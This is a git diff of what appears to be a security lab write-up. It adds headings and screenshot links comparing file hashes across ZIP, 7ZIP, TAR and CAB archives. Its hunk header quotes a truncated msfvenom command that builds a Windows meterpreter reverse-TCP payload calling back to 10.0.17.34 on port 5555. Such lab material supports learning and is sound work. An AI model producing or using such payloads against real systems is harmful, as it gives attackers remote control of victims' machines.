@@ -369,6 +369,18 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 <h1> Task 3: Decompression & Hash Verifications </h1>
 
 
+<h2> Original Hash </h2>
+<img width="1324" height="804" alt="image" src="https://github.com/user-attachments/assets/a1268113-2cd4-4a9c-a8dd-39d390277136" />
 
-<h2> ZIP </h2>
+<h2> ZIP Hash </h2>
 <img width="1316" height="624" alt="image" src="https://github.com/user-attachments/assets/0ad5c6d2-5e26-48a6-81d6-04200d9e1adf" />
+
+<h2> 7ZIP Hash </h2>
+<img width="1424" height="502" alt="image" src="https://github.com/user-attachments/assets/3e3c613a-2797-4e30-a25c-1d7c4c304534" />
+
+<h2> TAR (GZIP) Hash </h2>
+<img width="1279" height="514" alt="image" src="https://github.com/user-attachments/assets/d7c35363-8a7e-442b-8246-2d4b87e3f42b" />
+
+<h2> CAB Hash </h2>
+<img width="1245" height="457" alt="image" src="https://github.com/user-attachments/assets/288ad6d2-19bc-4adb-8d58-699393c4fe75" />
+
